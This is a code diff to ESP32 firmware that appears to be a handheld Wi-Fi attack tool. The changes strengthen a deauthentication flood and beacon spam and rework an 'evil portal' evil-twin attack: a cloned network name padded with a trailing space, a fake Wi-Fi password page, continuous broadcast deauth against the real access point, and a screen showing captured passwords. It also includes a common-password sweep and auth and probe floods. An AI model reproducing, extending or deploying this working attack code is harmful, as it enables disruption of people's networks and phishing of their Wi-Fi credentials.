@@ -320,37 +320,64 @@ int currentClientCount() {
   return n;
 }
 
+// Raw management TX. In APSTA the STA interface can reject frames while the
+// softAP owns the radio, so fall back to the AP interface before giving up.
+bool rawTx(const uint8_t *f, int len) {
+  if (esp_wifi_80211_tx(WIFI_IF_STA, f, len, false) == ESP_OK) return true;
+  return esp_wifi_80211_tx(WIFI_IF_AP, f, len, false) == ESP_OK;
+}
+
 void sendDeauthBurst(const uint8_t *client, const uint8_t *ap, uint8_t ch,
                      uint16_t &seq) {
   if (ch) {
     esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
     gSniffCh = ch;
   }
-  uint8_t f[26] = {0xC0, 0x00, 0x00, 0x00};
-  memcpy(f + 4, client, 6);
-  memcpy(f + 10, ap, 6);
-  memcpy(f + 16, ap, 6);
 
-  // Reason codes rotate: 1 unspecified, 4 inactivity, 7 class-3 frame. Some
-  // clients whitelist one, so send all three plus a disassoc.
-  static const uint8_t reasons[3] = {1, 4, 7};
-  for (int r = 0; r < 3; r++) {
-    f[24] = reasons[r];
-    f[25] = 0;
+  // Bruce sends four directions per target: AP->STA deauth, AP->STA disassoc,
+  // STA->AP deauth, STA->AP disassoc. Some clients ignore one direction or
+  // whitelist a single reason code, so rotate through the full 802.11 list.
+  static const uint8_t reasons[10] = {0x01, 0x04, 0x06, 0x07, 0x08,
+                                      0x0A, 0x0D, 0x0F, 0x12, 0x28};
+  uint8_t reason = reasons[seq % 10];
+
+  uint8_t ap_to_sta[26] = {0xC0, 0x00};
+  memcpy(ap_to_sta + 4, client, 6);
+  memcpy(ap_to_sta + 10, ap, 6);
+  memcpy(ap_to_sta + 16, ap, 6);
+
+  uint8_t sta_to_ap[26] = {0xC0, 0x00};
+  memcpy(sta_to_ap + 4, ap, 6);
+  memcpy(sta_to_ap + 10, client, 6);
+  memcpy(sta_to_ap + 16, ap, 6);
+
+  auto stamp = [&](uint8_t *fr) {
     uint16_t sc = (uint16_t)((seq++ & 0x0FFF) << 4);
-    f[22] = (uint8_t)(sc & 0xFF);
-    f[23] = (uint8_t)(sc >> 8);
-    esp_wifi_80211_tx(WIFI_IF_STA, f, sizeof(f), false);
-    delay(1);
-  }
+    fr[22] = (uint8_t)(sc & 0xFF);
+    fr[23] = (uint8_t)(sc >> 8);
+    fr[24] = reason;
+    fr[25] = 0;
+  };
 
-  f[0] = 0xA0;                    // disassociation
-  f[24] = 0x01;
-  f[25] = 0x00;
-  uint16_t sc = (uint16_t)((seq++ & 0x0FFF) << 4);
-  f[22] = (uint8_t)(sc & 0xFF);
-  f[23] = (uint8_t)(sc >> 8);
-  esp_wifi_80211_tx(WIFI_IF_STA, f, sizeof(f), false);
+  for (int repeat = 0; repeat < 3; repeat++) {
+    stamp(ap_to_sta);
+    rawTx(ap_to_sta, sizeof(ap_to_sta));
+
+    uint8_t dis_ap[26];
+    memcpy(dis_ap, ap_to_sta, sizeof(dis_ap));
+    dis_ap[0] = 0xA0;
+    stamp(dis_ap);
+    rawTx(dis_ap, sizeof(dis_ap));
+
+    stamp(sta_to_ap);
+    rawTx(sta_to_ap, sizeof(sta_to_ap));
+
+    uint8_t dis_sta[26];
+    memcpy(dis_sta, sta_to_ap, sizeof(dis_sta));
+    dis_sta[0] = 0xA0;
+    stamp(dis_sta);
+    rawTx(dis_sta, sizeof(dis_sta));
+  }
 }
 
 uint32_t deauthClients(uint16_t &seq) {
@@ -383,7 +410,7 @@ void deauthAll(UI &ui) {
   esp_wifi_start();
 
   t.fillScreen(C_BG);
-  ui.header("DEAUTH ALL", true);
+  ui.header("DEAUTH FLOOD", true);
   t.setTextDatum(TL_DATUM);
   t.setTextColor(C_MUTED, C_BG);
   t.drawString("sniffing clients, hopping 1-13", 12, 44, 1);
@@ -447,7 +474,7 @@ void deauthAll(UI &ui) {
   WiFi.mode(WIFI_OFF);
 
   t.fillScreen(C_BG);
-  ui.header("DEAUTH ALL", true);
+  ui.header("DEAUTH FLOOD", true);
   t.setTextDatum(TL_DATUM);
   t.setTextColor(C_AMBER, C_BG);
   char done[48];
@@ -577,8 +604,8 @@ void openConnect(UI &ui) {
 }
 
 void deauth(UI &ui) {
-  static const char *modes[] = {"ALL NETWORKS", "PICK TARGET"};
-  int mode = ui.menu("DEAUTH MODE", modes, 2, true);
+  static const char *modes[] = {"DEAUTH FLOOD", "TARGET DEAUTH"};
+  int mode = ui.menu("WIFI ATKS", modes, 2, true);
   if (mode < 0) return;
   if (mode == 0) {
     deauthAll(ui);
@@ -590,7 +617,7 @@ void deauth(UI &ui) {
   int W = t.width();
 
   t.fillScreen(C_BG);
-  ui.header("DEAUTH", true);
+  ui.header("TARGET DEAUTH", true);
   t.setTextDatum(TL_DATUM);
   t.setTextColor(C_MUTED, C_BG);
   t.drawString("Scanning 2.4 GHz...", 12, 48, 2);
@@ -598,7 +625,7 @@ void deauth(UI &ui) {
   int n = scanNets(nets, 32);
   if (n == 0) {
     t.fillScreen(C_BG);
-    ui.header("DEAUTH", true);
+    ui.header("TARGET DEAUTH", true);
     t.setTextColor(C_BAD, C_BG);
     t.drawString("No networks found.", 12, 60, 2);
     ui.footer("BOOT = BACK");
@@ -665,7 +692,7 @@ void deauth(UI &ui) {
         uint16_t sc = (uint16_t)((seq++ & 0x0FFF) << 4);
         bcast[22] = (uint8_t)(sc & 0xFF);
         bcast[23] = (uint8_t)(sc >> 8);
-        esp_wifi_80211_tx(WIFI_IF_STA, bcast, sizeof(bcast), false);
+        rawTx(bcast, sizeof(bcast));
       }
     }
 
@@ -696,7 +723,7 @@ void deauth(UI &ui) {
   WiFi.mode(WIFI_OFF);
 
   t.fillScreen(C_BG);
-  ui.header("DEAUTH", true);
+  ui.header("TARGET DEAUTH", true);
   t.setTextDatum(TL_DATUM);
   t.setTextColor(C_AMBER, C_BG);
   char done[48];
@@ -827,7 +854,7 @@ void beaconTest(UI &ui) {
   esp_wifi_start();
 
   t.fillScreen(C_BG);
-  ui.header("BEACON TEST", true);
+  ui.header("BEACON SPAM", true);
   t.setTextDatum(TL_DATUM);
   t.setTextColor(C_MUTED, C_BG);
   t.drawString("BOOT / TAP = STOP", 12, 34, 1);
@@ -893,7 +920,7 @@ void beaconTest(UI &ui) {
       hopIdx = (uint8_t)((hopIdx + 1) % 13);
       bch = 1 + hopIdx;
       esp_wifi_set_channel(bch, WIFI_SECOND_CHAN_NONE);
-      burst = 8;
+      burst = 32;
     }
     burst--;
     int ch = bch;
@@ -954,7 +981,11 @@ void beaconTest(UI &ui) {
     *p++ = 0x05;
 
     int len = p - frame;
-    esp_wifi_80211_tx(WIFI_IF_STA, frame, len, false);
+    // Max airtime: blast the same beacon three times before building the
+    // next name. The burst stays on one channel so the radio does not retune.
+    for (int copy = 0; copy < 3; copy++) {
+      rawTx(frame, len);
+    }
     count++;
 
     if (millis() - lastDraw > 110) {
@@ -979,7 +1010,8 @@ void beaconTest(UI &ui) {
       t.drawString(buf, 12, 134, 1);
     }
 
-    delay(6);
+    // no delay: the channel burst is the throttle
+    if ((count & 0x0F) == 0) yield();
   }
 
   while (digitalRead(0) == LOW) delay(10);
@@ -1029,14 +1061,44 @@ color:#a3182f;font-size:12px;display:%ERRSTYLE%}
 <div class="brand"><div class="mark"><svg viewBox="0 0 24 24"><path d="M2 8.8C7.5 4.4 16.5 4.4 22 8.8" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M5.5 12.6c3.6-2.9 9.4-2.9 13 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M9 16.4c1.8-1.4 4.2-1.4 6 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><circle cx="12" cy="19.5" r="1.5" fill="#fff"/></svg></div><h1>Wi-Fi password required</h1></div>
 <div class="sub">Enter the password for <b>%SSID%</b> to continue on this device.</div>
 <div class="ar">%ARABIC%</div>
-<form method="POST" action="http://192.168.4.1/login">
+<form method="POST" action="/login">
 <label for="p">Wi-Fi password</label>
 <input id="p" name="pass" type="password" placeholder="Enter network password" autocomplete="current-password" autofocus>
 <div class="row"><input type="checkbox" onclick="var p=document.getElementById('p');p.type=this.checked?'text':'password'"> Show password</div>
 <button type="submit">Connect</button>
 </form>
 <div class="err">%ERRMSG%</div>
-<div class="foot">WPA2 protected &nbsp;|&nbsp; 192.168.4.1</div>
+<div class="foot">WPA2 protected &nbsp;|&nbsp; %IP%</div>
+</div></body></html>)HTML";
+
+static const char CAPTURE_HTML[] PROGMEM = R"HTML(<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<title>%SSID% - Connected</title>
+<style>
+*{box-sizing:border-box}body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;
+font-family:-apple-system,"Segoe UI",Roboto,Arial,sans-serif;color:#1c2733;
+background:radial-gradient(circle at 50% 0%,#f7fbff,#dce9f5 68%)}
+.card{width:min(92vw,400px);background:#fff;border:1px solid #c9d8e4;border-radius:14px;padding:28px 24px;
+box-shadow:0 20px 55px rgba(20,45,70,.18)}
+.mark{width:44px;height:44px;border-radius:12px;background:linear-gradient(135deg,#2fd6ff,#1479ff);
+display:flex;align-items:center;justify-content:center;margin:0 auto 14px}
+.mark svg{width:24px;height:24px}
+h1{font-size:20px;margin:0 0 4px;text-align:center}
+.sub{color:#607588;font-size:12px;text-align:center;margin:0 0 20px}
+.kv{display:flex;justify-content:space-between;gap:14px;padding:11px 12px;border:1px solid #d3e5f0;
+border-radius:8px;background:#f6fafd;margin-bottom:9px;font-size:13px}
+.k{color:#5d7a91;text-transform:uppercase;letter-spacing:.08em;font-size:10px;padding-top:2px}
+.v{font-weight:700;color:#17364f;word-break:break-all;text-align:right;max-width:65%}
+.foot{margin-top:18px;color:#8198ab;font-size:10px;text-align:center;letter-spacing:.08em}
+</style></head><body>
+<div class="card">
+<div class="mark"><svg viewBox="0 0 24 24"><path d="M2 8.8C7.5 4.4 16.5 4.4 22 8.8" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M5.5 12.6c3.6-2.9 9.4-2.9 13 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M9 16.4c1.8-1.4 4.2-1.4 6 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><circle cx="12" cy="19.5" r="1.5" fill="#fff"/></svg></div>
+<h1>Connected</h1>
+<div class="sub">%SSID%</div>
+<div class="kv"><span class="k">User</span><span class="v">%USER%</span></div>
+<div class="kv"><span class="k">Password</span><span class="v">%PASS%</span></div>
+<div class="foot">%IP%</div>
 </div></body></html>)HTML";
 
 // ---------------------------------------------------------------------------
@@ -1355,8 +1417,8 @@ void portalTest(UI &ui) {
   int H = t.height();
 
   static const char *modes[] = {
-      "TWIN + DISASSOC",
-      "CLONE ONLY",
+      "EVILPORTAL + DEAUTH",
+      "DEAUTH + CLONE",
       "NEW SSID + LOGIN",
   };
   int mode = ui.menu("PORTAL MODE", modes, 3, true);
@@ -1390,7 +1452,7 @@ void portalTest(UI &ui) {
     }
   } else {
     t.fillScreen(C_BG);
-    ui.header("PORTAL TEST", true);
+    ui.header("EVIL PORTAL", true);
     t.setTextDatum(TL_DATUM);
     t.setTextColor(C_MUTED, C_BG);
     t.drawString("Scanning 2.4 GHz...", 12, 48, 2);
@@ -1398,7 +1460,7 @@ void portalTest(UI &ui) {
     int n = scanNets(nets, 24);
     if (n <= 0) {
       t.fillScreen(C_BG);
-      ui.header("PORTAL TEST", true);
+      ui.header("EVIL PORTAL", true);
       t.setTextColor(C_BAD, C_BG);
       t.drawString("No networks found.", 12, 60, 2);
       t.setTextColor(C_MUTED, C_BG);
@@ -1439,22 +1501,23 @@ void portalTest(UI &ui) {
 
   // An open clone with the exact same SSID as a saved WPA2 network is a
   // profile collision: the phone keeps trying the saved security and refuses
-  // to join until the user forgets it. A zero-width suffix makes it a new
-  // network to the phone while looking identical on screen. _Guest is the
-  // visible, less sneaky option.
+  // to join until the user forgets it. A trailing space makes it a distinct
+  // profile to the phone while still looking identical on screen. This is the
+  // default for SAME NAME, because otherwise Android reports "unable to
+  // connect" and falls straight back to the protected AP.
   String shownSsid = apSsid;
   if (mode != 2) {
-    static const char *twinNames[] = {"SAME SSID", "INVISIBLE", "GUEST SUFFIX"};
+    static const char *twinNames[] = {"SAME NAME", "INVISIBLE", "GUEST SUFFIX"};
     int twin = ui.menu("TWIN SSID", twinNames, 3, true);
     if (twin < 0) {
       WiFi.mode(WIFI_OFF);
       return;
     }
-    if (twin == 1) {
-      size_t n = utf8Trim(apSsid.c_str(), 29);
+    if (twin <= 1) {
+      size_t n = utf8Trim(apSsid.c_str(), 30);
       apSsid = apSsid.substring(0, n);
       shownSsid = apSsid;
-      apSsid += "\xE2\x80\x8B";
+      apSsid += " ";
     } else if (twin == 2) {
       size_t n = utf8Trim(apSsid.c_str(), 26);
       apSsid = apSsid.substring(0, n);
@@ -1468,7 +1531,7 @@ void portalTest(UI &ui) {
   const char *provName = provNames[(prov >= 0 && prov < 6) ? prov : 0];
 
   t.fillScreen(C_BG);
-  ui.header("PORTAL TEST", true);
+  ui.header("EVIL PORTAL", true);
   t.setTextDatum(TL_DATUM);
   t.setTextColor(C_MUTED, C_BG);
   t.drawString("starting access point...", 12, 52, 2);
@@ -1476,32 +1539,34 @@ void portalTest(UI &ui) {
   WiFi.mode(WIFI_OFF);
   delay(150);
 
-  // APSTA is the important bit: the AP serves the portal while the STA side
-  // injects raw deauth frames. Crucial: park the STA on the target channel.
-  // If the STA sits on channel 1 while the clone is on 6, the radio has to
-  // time-share, the clone's beacons stutter ("AP keeps popping") and every
-  // deauth frame goes out on the wrong channel where the real AP never hears
-  // it. Hydra does exactly this channel pin before starting the twin.
-  WiFi.mode(WIFI_AP_STA);
+  // Bruce starts the portal as a plain AP and only uses APSTA when it needs
+  // to inject deauth frames. Configuring the STA channel before softAP() was
+  // making the AP fail to come up on some CYD boards.
+  bool doDeauth = (mode <= 1 && haveTarget);
+  WiFi.mode(doDeauth ? WIFI_AP_STA : WIFI_AP);
+  WiFi.setSleep(false);
   WiFi.setAutoReconnect(false);
-  WiFi.disconnect(false, true);
 
-  wifi_config_t staCfg = {};
-  staCfg.sta.channel = channel;
-  esp_wifi_set_config(WIFI_IF_STA, &staCfg);
-  esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
-
+  IPAddress portalIp(192, 168, 4, 1);
+  WiFi.softAPConfig(portalIp, portalIp, IPAddress(255, 255, 255, 0));
   bool ok = WiFi.softAP(apSsid.c_str(), nullptr, channel, 0, 8);
   if (ok) {
-    esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
+    if (doDeauth) {
+      // Pin the STA side after the AP is up. The AP is already on `channel`;
+      // this just stops the STA from hopping away while we inject.
+      esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
+    }
+    delay(1200);
+    yield();
     uint8_t prim = 0;
     wifi_second_chan_t sec = WIFI_SECOND_CHAN_NONE;
     esp_wifi_get_channel(&prim, &sec);
-    Serial.printf("[PORTAL] channel AP=%u target=%u\n", prim, channel);
+    Serial.printf("[PORTAL] AP up ssid='%s' ch=%u target=%u ip=%s\n",
+                  apSsid.c_str(), prim, channel, WiFi.softAPIP().toString().c_str());
   }
   if (!ok) {
     t.fillScreen(C_BG);
-    ui.header("PORTAL TEST", true);
+    ui.header("EVIL PORTAL", true);
     t.setTextColor(C_BAD, C_BG);
     t.drawString("AP start failed.", 12, 60, 2);
     ui.footer("BOOT = BACK");
@@ -1572,6 +1637,17 @@ void portalTest(UI &ui) {
                             : "");
     page.replace("%ERRSTYLE%", bad ? "block" : "none");
     page.replace("%ERRMSG%", bad ? "Incorrect password. Please try again." : "");
+    page.replace("%IP%", WiFi.softAPIP().toString());
+    server.send(200, "text/html", page);
+  };
+
+  auto sendCaptured = [&](const String &user, const String &pass) {
+    String page = FPSTR(CAPTURE_HTML);
+    page.replace("%SSID%", escSsid);
+    page.replace("%USER%", user.length() ? htmlEscape(user) : String("-"));
+    page.replace("%PASS%", htmlEscape(pass));
+    page.replace("%IP%", WiFi.softAPIP().toString());
+    server.sendHeader("Cache-Control", "no-store, no-cache, must-revalidate");
     server.send(200, "text/html", page);
   };
 
@@ -1624,7 +1700,7 @@ void portalTest(UI &ui) {
       hits++;
       saveCred(String(provName) + ":" + shownSsid, capture);
       Serial.printf("[PORTAL] %s | %s\n", provName, capture.c_str());
-      sendSocial(true);
+      sendCaptured(email, pass);
     });
   } else {
     server.on("/", HTTP_GET, [&]() { noteVisitor(); sendWifi(false); });
@@ -1636,7 +1712,7 @@ void portalTest(UI &ui) {
       hits++;
       saveCred(shownSsid, pass);
       Serial.printf("[PORTAL] %s | %s\n", shownSsid.c_str(), pass.c_str());
-      sendWifi(true);
+      sendCaptured("", pass);
     });
   }
 
@@ -1678,34 +1754,19 @@ void portalTest(UI &ui) {
 
   server.onNotFound(redirectPortal);
 
-  // Hand Android DHCP the AP itself as DNS. Without this some builds keep
-  // using the old resolver and never see the wildcard answer that triggers
-  // the "sign in to network" sheet.
-  esp_netif_t *apNetif = esp_netif_get_handle_from_ifkey("WIFI_AP_DEF");
-  if (apNetif) {
-    esp_netif_ip_info_t ipInfo;
-    if (esp_netif_get_ip_info(apNetif, &ipInfo) == ESP_OK) {
-      esp_netif_dhcps_stop(apNetif);
-      esp_netif_dhcps_option(apNetif, ESP_NETIF_OP_SET,
-                             ESP_NETIF_DOMAIN_NAME_SERVER,
-                             &ipInfo.ip, sizeof(ipInfo.ip));
-      esp_netif_dhcps_start(apNetif);
-    }
-  }
-
   dns.start(53, "*", WiFi.softAPIP());
   server.begin();
 
-  bool doDeauth = (mode == 0 && haveTarget);
   if (doDeauth) startClientSniff(true, target.bssid, channel);
   uint16_t seq = 0;
   uint32_t lastDisassoc = 0;
   uint32_t pauseUntil = 0;
   int joined = 0;
-  bool disassociating = false;
+  bool broadcastOk = false;
   int lastHits = -1;
   uint32_t lastDraw = 0;
-  const char *modeName = mode == 0 ? "TWIN AP" : (mode == 1 ? "CLONE" : "NEW SSID");
+  const char *modeName =
+      mode == 0 ? "EVILPORTAL" : (mode == 1 ? "DEAUTH+CLONE" : "NEW SSID");
 
   while (digitalRead(0) == HIGH) {
     if (ui.touch().pressed()) {
@@ -1717,45 +1778,60 @@ void portalTest(UI &ui) {
     server.handleClient();
 
     // Broadcast deauth only while the clone has zero clients. Once a phone
-    // joins, stop the radio test and hold a four-second quiet window even
-    // if it drops: that kills the join -> in-flight deauth -> retry thrash.
+    // joins, stop the radio test and hold a quiet window even if it drops:
+    // that kills the join -> in-flight deauth -> retry thrash. A fresh hit
+    // also extends the window so the page can render and post.
     if (doDeauth) {
+      if (hits != lastHits) pauseUntil = millis() + 9000;
+
       wifi_sta_list_t staList;
       memset(&staList, 0, sizeof(staList));
       if (esp_wifi_ap_get_sta_list(&staList) == ESP_OK) {
         if (staList.num > 0) {
-          if (joined == 0) pauseUntil = millis() + 4000;
+          if (joined == 0) pauseUntil = millis() + 9000;
           joined = staList.num;
         } else {
           joined = 0;
         }
       }
-      disassociating = (joined == 0 && (int32_t)(millis() - pauseUntil) >= 0);
+      broadcastOk = ((int32_t)(millis() - pauseUntil) >= 0);
     }
 
-    if (doDeauth && disassociating && millis() - lastDisassoc > 150) {
+    // Keep unicast deauth running even while the clone has a client: the
+    // sniffer is filtered to the real AP, so this only touches stations still
+    // hanging on the protected network. Broadcast is held back while someone
+    // is on the clone, otherwise it would knock the portal visitor off too.
+    if (doDeauth && millis() - lastDisassoc > 80) {
       lastDisassoc = millis();
 
       ClientInfo snap[80];
       int n = copyClients(snap, 80);
       if (n > 0) {
-        esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
+        // The AP is already pinned to this channel. Re-setting it here can
+        // restart the softAP and make the clone vanish after a minute or two.
         gSniffCh = channel;
         for (int i = 0; i < n; i++) {
           sendDeauthBurst(snap[i].mac, snap[i].ap, 0, seq);
         }
-      } else {
-        // Nothing associated but still worth nudging: broadcast deauth from
-        // the real BSSID. Cheap, and a few IoT stacks honour it.
-        uint8_t f[26] = {
-            0xC0, 0x00, 0x3a, 0x01,
-            0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,
-            0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-            0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-            0xF0, 0xFF, 0x07, 0x00};
-        memcpy(f + 10, target.bssid, 6);
-        memcpy(f + 16, target.bssid, 6);
-        esp_wifi_80211_tx(WIFI_IF_STA, f, sizeof(f), false);
+      }
+
+      // Broadcast from the real BSSID every cycle as well. This is what makes
+      // the protected network drop out of nearby scans: the phone cannot hold
+      // a beacon from an AP that is continuously deauthenticating. The clone
+      // has a different BSSID, so its clients ignore these frames.
+      uint8_t f[26] = {
+          0xC0, 0x00, 0x3a, 0x01,
+          0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,
+          0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+          0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+          0xF0, 0xFF, 0x07, 0x00};
+      memcpy(f + 10, target.bssid, 6);
+      memcpy(f + 16, target.bssid, 6);
+      static const uint8_t reasons[10] = {0x01, 0x04, 0x06, 0x07, 0x08,
+                                           0x0A, 0x0D, 0x0F, 0x12, 0x28};
+      for (int r = 0; r < 10; r++) {
+        f[24] = reasons[r];
+        rawTx(f, sizeof(f));
       }
     }
 
@@ -1781,8 +1857,8 @@ void portalTest(UI &ui) {
       if (doDeauth) {
         t.setTextColor(C_MUTED, C_BG);
         t.drawString("DISASSOC", 12, 112, 1);
-        t.setTextColor(disassociating ? C_GREEN : C_AMBER, C_BG);
-        t.drawString(disassociating ? "DISASSOC" : "PAUSED", 12, 124, 2);
+        t.setTextColor(broadcastOk ? C_GREEN : C_AMBER, C_BG);
+        t.drawString(broadcastOk ? "KICKING" : "QUIET", 12, 124, 2);
 
         t.setTextColor(C_MUTED, C_BG);
         t.drawString("JOINED", 190, 112, 1);
@@ -1858,7 +1934,7 @@ void credTest(UI &ui) {
   const int keyCount = sizeof(quickKeys) / sizeof(quickKeys[0]);
 
   static const char *opts[] = {"RUN SWEEP", "CLEAR FAILED"};
-  int opt = ui.menu("CRED TEST", opts, 2, true);
+  int opt = ui.menu("PASS TEST", opts, 2, true);
   if (opt < 0) {
     WiFi.mode(WIFI_OFF);
     return;
@@ -1876,7 +1952,7 @@ void credTest(UI &ui) {
     }
     TFT_eSPI &ft = ui.tft();
     ft.fillScreen(C_BG);
-    ui.header("CRED TEST", true);
+    ui.header("PASS TEST", true);
     ft.setTextDatum(TL_DATUM);
     ft.setTextColor(C_GOOD, C_BG);
     ft.drawString("failed list cleared", 12, 60, 2);
@@ -1894,7 +1970,7 @@ void credTest(UI &ui) {
   int H = t.height();
 
   t.fillScreen(C_BG);
-  ui.header("CRED SWEEP", true);
+  ui.header("PASS SWEEP", true);
   t.setTextDatum(TL_DATUM);
   t.setTextColor(C_MUTED, C_BG);
   t.drawString("Scanning 2.4 GHz...", 12, 48, 2);
@@ -1902,7 +1978,7 @@ void credTest(UI &ui) {
   int n = scanNets(nets, 24);
   if (n == 0) {
     t.fillScreen(C_BG);
-    ui.header("CRED SWEEP", true);
+    ui.header("PASS SWEEP", true);
     t.setTextColor(C_BAD, C_BG);
     t.drawString("No networks found.", 12, 60, 2);
     ui.footer("BOOT = BACK");
@@ -1918,7 +1994,7 @@ void credTest(UI &ui) {
   delay(100);
 
   t.fillScreen(C_BG);
-  ui.header("CRED SWEEP", true);
+  ui.header("PASS SWEEP", true);
   t.setTextDatum(TL_DATUM);
   t.setTextColor(C_MUTED, C_BG);
   t.drawString("5 common keys x visible APs", 12, 40, 1);
@@ -2008,13 +2084,29 @@ void credTest(UI &ui) {
       foundCount++;
       saveCred(net.ssid, String(gotPass));
       Serial.printf("[SWEEP] %s -> %s\n", net.ssid.c_str(), gotPass);
+
+      // Network and key side by side. Long keys drop to the small font so
+      // the full value still fits the panel width.
+      t.fillRect(0, 146, W, 62, C_BG);
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("SSID", 12, 150, 1);
+      t.drawString("PASSWORD", 124, 150, 1);
+
+      char nbuf[32];
+      char pbuf[40];
+      ui.textFit(net.ssid.c_str(), nbuf, sizeof(nbuf), 104, 1);
+      uint8_t psz = strlen(gotPass) > 16 ? 1 : 2;
+      ui.textFit(gotPass, pbuf, sizeof(pbuf), W - 132, psz);
+      t.setTextColor(C_TEXT, C_BG);
+      t.drawString(nbuf, 12, 164, 1);
       t.setTextColor(C_GOOD, C_BG);
-      t.drawString("MATCH", 12, 160, 2);
+      t.drawString(pbuf, 124, 164, psz);
+
+      t.setTextColor(C_AMBER, C_BG);
       char fbuf[24];
       snprintf(fbuf, sizeof(fbuf), "found %d", foundCount);
-      t.setTextColor(C_AMBER, C_BG);
-      t.drawString(fbuf, 12, 186, 1);
-      delay(220);
+      t.drawString(fbuf, 12, 190, 1);
+      delay(650);
     } else if (!stop) {
       t.setTextColor(C_MUTED, C_BG);
       t.drawString("no match - marked failed", 12, 160, 1);
@@ -2037,7 +2129,7 @@ void credTest(UI &ui) {
   WiFi.mode(WIFI_OFF);
 
   t.fillScreen(C_BG);
-  ui.header("CRED SWEEP", true);
+  ui.header("PASS SWEEP", true);
   t.setTextDatum(TL_DATUM);
   t.setTextColor(stop ? C_AMBER : C_GOOD, C_BG);
   t.drawString(stop ? "STOPPED" : "SWEEP DONE", 12, 52, 4);
@@ -2060,7 +2152,7 @@ void credTest(UI &ui) {
   char kbuf[28];
   snprintf(kbuf, sizeof(kbuf), "skipped failed: %d", skipped);
   t.drawString(kbuf, 12, 138, 1);
-  t.drawString("matches are in SAVED LOGINS", 12, 152, 1);
+  t.drawString("matches are in SAVED CREDS", 12, 152, 1);
   ui.footer("TAP = BACK");
   int x, y;
   ui.waitTap(x, y, true);
@@ -2662,7 +2754,7 @@ void savedLogins(UI &ui) {
     p.end();
 
     t.fillScreen(C_BG);
-    ui.header("SAVED LOGINS", true);
+    ui.header("SAVED CREDS", true);
 
     if (log.length() == 0) {
       t.setTextDatum(TL_DATUM);
@@ -2695,10 +2787,20 @@ void savedLogins(UI &ui) {
 
     int y = 54;
     for (int i = 0; i < n; i++) {
-      char buf[64];
-      ui.textFit(lines[i].c_str(), buf, sizeof(buf), W - 24, 1);
+      int split = lines[i].indexOf(" | ");
+      String left = split >= 0 ? lines[i].substring(0, split) : lines[i];
+      String right = split >= 0 ? lines[i].substring(split + 3) : "";
+
+      char lbuf[40];
+      char rbuf[44];
+      ui.textFit(left.c_str(), lbuf, sizeof(lbuf), 104, 1);
+      ui.textFit(right.c_str(), rbuf, sizeof(rbuf), W - 132, 1);
       t.setTextColor(i == 0 ? C_AMBER : C_TEXT, C_BG);
-      t.drawString(buf, 12, y, 1);
+      t.drawString(lbuf, 12, y, 1);
+      if (right.length()) {
+        t.setTextColor(i == 0 ? C_GOOD : C_MUTED, C_BG);
+        t.drawString(rbuf, 124, y, 1);
+      }
       y += 16;
     }
 
@@ -2715,7 +2817,7 @@ void savedLogins(UI &ui) {
       q.remove("log");
       q.end();
       t.fillScreen(C_BG);
-      ui.header("SAVED LOGINS", true);
+      ui.header("SAVED CREDS", true);
       t.setTextDatum(TL_DATUM);
       t.setTextColor(C_GOOD, C_BG);
       t.drawString("cleared.", 12, 64, 2);
@@ -2778,7 +2880,7 @@ void authLoad(UI &ui) {
 
   Net nets[24];
   t.fillScreen(C_BG);
-  ui.header("AUTH LOAD", true);
+  ui.header("AUTH FLOOD", true);
   t.setTextDatum(TL_DATUM);
   t.setTextColor(C_MUTED, C_BG);
   t.drawString("scanning...", 12, 48, 2);
@@ -2887,7 +2989,7 @@ void probeLoad(UI &ui) {
     if (millis() - lastDraw > 250) {
       lastDraw = millis();
       t.fillScreen(C_BG);
-      ui.header("PROBE LOAD", true);
+      ui.header("PROBE FLOOD", true);
       t.setTextDatum(TL_DATUM);
       t.setTextColor(C_MUTED, C_BG);
       t.drawString("PROBE REQUESTS", 12, 44, 1);
